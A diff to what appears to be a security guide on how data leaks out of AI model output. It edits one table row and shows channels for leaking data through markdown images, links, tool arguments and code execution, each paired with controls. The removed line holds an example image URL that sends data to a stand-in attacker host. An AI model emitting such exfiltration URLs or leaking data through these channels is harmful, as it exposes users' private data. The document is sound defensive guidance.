@@ -57,7 +57,7 @@ review or pass only the visible text marked as incomplete.
 
 | Channel | How data leaves | Control |
 |---|---|---|
-| Markdown or HTML image in model output | renderer fetches `https://attacker/?d=<data>` with no click | do not auto-load remote images from model output; allow only listed domains or serve through your proxy; CSP `img-src` limited to your origins (derived rule, see Not verified) |
+| Markdown or HTML image in model output | renderer fetches an attacker-controlled image address carrying the data in its query, with no click | do not auto-load remote images from model output; allow only listed domains or serve through your proxy; a content security policy whose image source list is limited to your origins (derived rule, see Not verified) |
 | Link in model output | user clicks a URL carrying data in path or query | show the full destination; strip or neutralize links to domains outside an allowlist; no auto-preview fetch of model-emitted links (derived rule) |
 | Tool argument | model calls send, post, fetch or write with data in a body, URL or recipient | egress allowlist per tool, recipient allowlist or approval showing the exact arguments; log and alert on a "sensitive read then external send" chain (ASI02), and require approval for it or block it (derived rule); redirect policy and connect-time IP validation for a fetch tool: change-risk-review trigger 2, if available |
 | Code execution | generated code opens a socket or DNS lookup | sandbox with no network egress and no secrets (ASI05) |
